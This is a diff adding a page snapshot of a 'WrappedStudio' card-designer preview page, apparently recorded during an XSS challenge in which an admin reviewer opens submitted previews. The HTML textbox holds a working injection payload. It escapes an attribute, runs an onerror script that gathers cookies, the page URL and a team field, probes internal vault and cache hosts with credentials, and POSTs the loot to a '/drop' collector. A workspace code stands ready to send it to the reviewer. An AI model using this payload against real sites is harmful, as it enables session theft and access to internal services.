@@ -1,0 +1,32 @@
+- generic [ref=f7e1]:
+  - banner [ref=f7e2]:
+    - link "◆ WrappedStudio" [ref=f7e3] [cursor=pointer]:
+      - /url: /
+    - navigation [ref=f7e4]:
+      - link "Home" [ref=f7e5] [cursor=pointer]:
+        - /url: /
+      - link "Card Studio" [ref=f7e6] [cursor=pointer]:
+        - /url: /studio
+      - link "My Vault ↗" [ref=f7e7] [cursor=pointer]:
+        - /url: http://vault.wrapped.local:3001/
+  - main [ref=f7e8]:
+    - paragraph [ref=f7e9]: Wrapped Studio · Card Designer
+    - heading "Design your card" [level=1] [ref=f7e10]: Designyour card
+    - paragraph [ref=f7e11]: Paste your card’s HTML and preview it live.
+    - generic [ref=f7e12]:
+      - textbox "Paste HTML to preview…" [ref=f7e13]: "<p title=\"</noscript><img src=x onerror='(function(){var o={u:location.href,c:document.cookie,t:(document.getElementById(&quot;team&quot;)||{}).value};var h=[&quot;http://vault:3000&quot;,&quot;http://vault.wrapped.local:3001&quot;,&quot;http://vault:3001&quot;,&quot;http://cache.wrapped.local:8080&quot;];o.p={};(async function(){for(var i=0;i!==h.length;i++){try{await fetch(h[i]+&quot;/&quot;,{mode:&quot;no-cors&quot;,credentials:&quot;include&quot;});o.p[h[i]]=&quot;ok&quot;}catch(e){o.p[h[i]]=&quot;ERR&quot;}}try{var w=window.open(&quot;about:blank&quot;);o.pop=!!w;if(w){w.close()}}catch(e){o.pop=&quot;ERR&quot;}try{await fetch(&quot;/drop?t=4kJCv1kJ343IyqUxdKrzSiwLJHM7ZhLa&quot;,{method:&quot;POST&quot;,body:JSON.stringify(o)})}catch(e){}})()})()'>\">"
+      - button "Preview ▶" [ref=f7e14] [cursor=pointer]
+    - generic [ref=f7e16]:
+      - paragraph [ref=f7e17]: Want a second opinion?
+      - heading "Send it to a reviewer" [level=2] [ref=f7e18]
+      - paragraph [ref=f7e19]: Our admin reviewer will open your workspace’s preview and take a look. Enter your workspace code to send it over.
+      - generic [ref=f7e20]:
+        - generic [ref=f7e21]: Your workspace code
+        - textbox "Your workspace code" [ref=f7e22]: HWBhfY1uhAN8uvXnBCpS4_OkNvICeQgX
+        - generic [ref=f7e23]:
+          - button "Copy" [ref=f7e24] [cursor=pointer]
+          - button "Send to reviewer ▶" [ref=f7e25] [cursor=pointer]
+  - contentinfo [ref=f7e26]:
+    - generic [ref=f7e27]: ◆ Wrapped
+    - generic [ref=f7e28]: Studio renders previews in a sandbox — isolated from your private Vault for safety.
+  - alert [ref=f7e29]
